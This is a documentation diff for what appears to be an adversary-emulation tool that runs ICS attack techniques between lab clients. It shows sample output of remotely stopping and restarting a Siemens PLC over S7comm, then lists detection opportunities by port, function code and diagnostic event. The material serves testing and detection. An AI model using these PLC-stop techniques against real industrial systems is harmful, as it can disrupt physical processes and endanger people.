+- **Ctrl-C (SIGINT), SIGTERM or SIGHUP at a client** cleans up before the client exits (status 130), for every dispatch it runs, ICS or Enterprise, attacker or victim: a victim's device stops at once and still reports ("stopped by a signal to this client ..."), an attacker sends nothing more but the requests that put back what it changed -- the S7 and Modbus techniques of one connection finish their short exchange instead, but T0858-MODBUS does not stop a PLC it has not stopped yet, and T0801-S7 and T0801-MODBUS poll no more --, its log is removed, and the results go to the hive before the process ends. Nothing new starts after the signal: a dispatch that arrives then is reported as "not started (interrupted)". At most 120 seconds are waited.
+
+Example (`voltron run` of T0858-S7, attacker client1 192.0.2.10, victim client2 192.0.2.20):
+
+```
+  Attacker client1: Success
+    connection 192.0.2.10:54484 -> 192.0.2.20:102, 7 request(s), 7 repl(ies)
+    state changes sent: Stop (PLC STOP (P_PROGRAM)), Start (PI P_PROGRAM (warm restart))
+    result: Change Operating Mode (S7comm): Voltron peer 192.0.2.20:102 (192.0.2.20:102): RUN (SZL 0x0424 event 0x5144, mode 0x08) -> PLC STOP -> STOP (SZL 0x0424 event 0x510b, mode 0x03) -> PI P_PROGRAM (warm restart) acknowledged -> RUN (SZL 0x0424 event 0x5144, mode 0x08)
+  Victim client2: Success
+    S7comm device on 192.0.2.20:102 (the standard port 102), for 192.0.2.10
+    served 7 request(s) from 192.0.2.10:54484: COTP Connection Request x1, Setup Communication x1, Read SZL 0x0424 x3, PLC STOP x1, PI P_PROGRAM warm restart x1
+    state changes: PLC STOP (RUN -> STOP), PI P_PROGRAM warm restart (STOP -> RUN)
+    ended: the peer closed the connection, or was idle
+  VERDICT: FLOW PROVEN -- client1 192.0.2.10:54484 -> client2 192.0.2.20:102: the victim's device (S7comm) served 7 request(s) from 192.0.2.10:54484 (COTP Connection Request x1, Setup Communication x1, Read SZL 0x0424 x3, PLC STOP x1, PI P_PROGRAM warm restart x1); the attacker got valid answers; both ends saw the same connection
+```
+
+The victim's client run without root (no CAP_NET_BIND_SERVICE), so its device listened on 10102 (`voltron run` exits 1):
+
+```
+  VERDICT: FLOW PROVEN ON FALLBACK PORT -- client1 192.0.2.10:54084 -> client3 192.0.2.20:10102: the victim's device (S7comm) served 4 request(s) from 192.0.2.10:54084 (COTP Connection Request x1, Setup Communication x1, Read SZL 0x0424 x1, Read SZL 0x0232 x1); the attacker got valid answers; both ends saw the same connection; ON THE FALLBACK PORT 10102 ONLY (the fallback port 10102: 102 may not be bound by this process (no root, no CAP_NET_BIND_SERVICE)): the path on 102/tcp was not tested, and a firewall or a sensor keyed on 102/tcp (Zeek's ICSNPP, Suricata's detection ports) treats 10102 otherwise -- run the victim's client as root or with CAP_NET_BIND_SERVICE, with 102 free
+```
+
+And a dispatch that names a second target beside the victim: nothing is dispatched, and `voltron run` exits 1:
+
+```
+two targets are named, the victim client2 and 10.0.0.5 (the target_host parameter): nothing was run -- drop --victim or target_host
+```
+
+### Detection opportunities
+
+- ICS protocols from a host that is not an engineering station, HMI, historian or SCADA master: TCP 102 (TPKT/COTP/S7comm, or MMS), TCP 502 (Modbus/TCP, UMAS function code 0x5A), TCP 2404 (IEC 104), TCP 20000 (DNP3), TCP 44818 (EtherNet/IP), TCP 20256 (PCOM) and UDP 1502 (TriStation). What each technique with its own section above shows is said there.
+- OT network sensors (Claroty, Nozomi Networks, Dragos, Cortex XDR/XSIAM with OT data) decode each function below. Zeek decodes S7comm only with CISA's ICSNPP-S7comm package (stock Zeek has no S7comm analyser), and Suricata has no S7comm parser, so there S7 is matched on its bytes; Zeek's Modbus analyser and Suricata's Modbus parser decode the MBAP header and function code, so UMAS shows as function code 0x5A and its subfunctions are matched on their bytes (`5a <key> <subfunction>`). The functions: SZL identification reads (the PLCScan / nmap s7-info / Snap7 sequence), block listing and upload, Write Var to DB and Q areas, PLC STOP (job 0x29) and PI P_PROGRAM (job 0x28), request download (0x1A) with the CPU-initiated 0x1B/0x1C, PI `_INSE`/`_DELE`; Modbus FC 2B/0E and 0x11 fingerprinting, FC 05/06/0F/10 writes, runs of exception 02 (an address-space scan), UMAS TAKE_PLC_RESERVATION, STOP_PLC and START_PLC.
+- On a real CPU: the diagnostic buffer (0x4304 STOP by a PG, 0x4301, 0x1381 restart request, 0x4302) and the program's checksums (SZL 0x0232) record the STOP, restart and download.
